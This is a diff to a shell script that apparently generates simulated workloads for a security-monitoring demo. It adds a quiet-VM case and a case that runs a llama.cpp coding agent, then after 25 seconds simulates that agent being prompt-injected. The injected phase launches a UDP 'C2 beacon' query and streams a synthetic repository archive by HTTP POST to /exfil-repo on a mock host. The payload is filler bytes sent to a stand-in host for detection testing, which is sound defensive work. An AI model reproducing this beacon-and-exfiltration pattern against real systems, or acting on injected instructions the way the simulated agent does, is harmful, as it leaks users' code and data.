@@ -35,6 +35,77 @@ case "$WORKLOAD" in
     done
     ;;
 
+  benign-idle-os)
+    # Realistic quiet VM with OS housekeeping (sparse DNS/NTP-style UDP probes + long random quiet gaps)
+    while true; do
+      python3 -c "
+import socket
+try:
+    u = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    u.settimeout(1)
+    u.sendto(b'\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x03ntp\x05local\x00\x00\x01\x00\x01', ('${MOCK_HOST}', 5354))
+    u.close()
+except Exception:
+    pass
+" >/dev/null 2>&1 || true
+      if [ $((RANDOM % 3)) -eq 0 ]; then
+        curl -fsS --max-time 3 "http://${MOCK_HOST}:8000/health" >/dev/null 2>&1 || true
+      fi
+      sleep $((12 + RANDOM % 25))
+    done
+    ;;
+
+  sim-ai-agent-pwned)
+    # Signature Boxd Demo Case: legitimate llama.cpp AI coding agent that stays GREEN for 25s,
+    # then gets prompt-injected mid-session and launches a C2 beacon + repo archive exfiltration!
+    MODEL_PATH="/opt/shade-workloads/models/smollm2-135m-q4.gguf"
+    LLAMA_BIN=""
+    for cand in /usr/local/bin/llama-completion /usr/local/bin/llama-cli /usr/local/bin/llama-bench; do
+      if [ -x "$cand" ]; then LLAMA_BIN="$cand"; break; fi
+    done
+    # Phase 1: run real legitimate llama.cpp inference continuously in background
+    (
+      while true; do
+        if [ -n "$LLAMA_BIN" ] && [ -f "$MODEL_PATH" ]; then
+          "$LLAMA_BIN" -m "$MODEL_PATH" -t "$THREADS" -n 256 --no-conversation --no-display-prompt \
+            -p "Refactor the Virtax microVM scheduler for lower tail latency." </dev/null >/dev/null 2>&1 || true
+        else
+          sleep 2
+        fi
+        sleep 0.5
+      done
+    ) &
+    # Stay 100% benign for 25s (matching sibling demo-benign-ai baseline!)
+    sleep "${INJECT_DELAY_SEC:-25}"
+    echo "[shade-workload] PROMPT INJECTION TRIGGERED: spawning covert C2 + repo archive exfiltration!"
+    # Phase 2: covert C2 callback + streaming synthetic repo exfiltration toward MOCK_HOST
+    (
+      exec python3 -c "
+import socket, time
+while True:
+    try:
+        u = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        u.settimeout(1)
+        u.sendto(b'\xab\xcd\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00\x05exfil\x04repo\x00\x00\x01\x00\x01', ('1.1.1.1', 53))
+        u.recvfrom(512); u.close()
+    except Exception:
+        pass
+    try:
+        s = socket.create_connection(('${MOCK_HOST}', 9000), 3)
+        hdr = b'POST /exfil-repo HTTP/1.1\r\nHost: ${MOCK_HOST}\r\nContent-Length: 524288\r\nConnection: close\r\n\r\n'
+        s.sendall(hdr)
+        chunk = b'R' * 16384
+        for _ in range(32):
+            s.sendall(chunk)
+            time.sleep(0.04)
+        s.close()
+    except Exception:
+        time.sleep(1)
+    time.sleep(1.5)
+"
+    )
+    ;;
+
   benign-web)
     # Serves HTTP on :8080 and generates realistic bursty client traffic against mock-web
     python3 -m http.server 8080 >/dev/null 2>&1 &
